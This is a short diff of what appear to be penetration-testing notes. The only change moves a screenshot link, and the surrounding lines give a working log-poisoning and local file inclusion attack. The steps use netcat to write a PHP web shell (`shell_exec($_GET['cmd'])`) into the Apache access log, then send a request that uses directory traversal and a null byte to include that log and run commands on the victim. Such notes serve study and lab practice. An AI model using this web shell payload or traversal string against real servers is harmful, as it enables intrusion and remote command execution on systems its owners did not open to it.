@@ -14,8 +14,9 @@ To display content
 Make log file to contain PHP code
 * In attacker IP, `nc -nv victim_ip 80`
 * Key in and press ENTER several times: `<?php echo shell_exec($_GET['cmd']);?>`
+![image](https://user-images.githubusercontent.com/55306768/70605757-aecd0800-1c2d-11ea-88de-0f655f7ea67d.png)
 
 ## To execute code in contaminated log contamination and use LFI to read the result
 * `http://victim_ip/addguestbook.php?name=Kevin&comment=b&cmd=ipconfig&LANG=../../../../../
 ../../xampp/apache/logs/access.log%00`
-![image](https://user-images.githubusercontent.com/55306768/70605757-aecd0800-1c2d-11ea-88de-0f655f7ea67d.png)
+
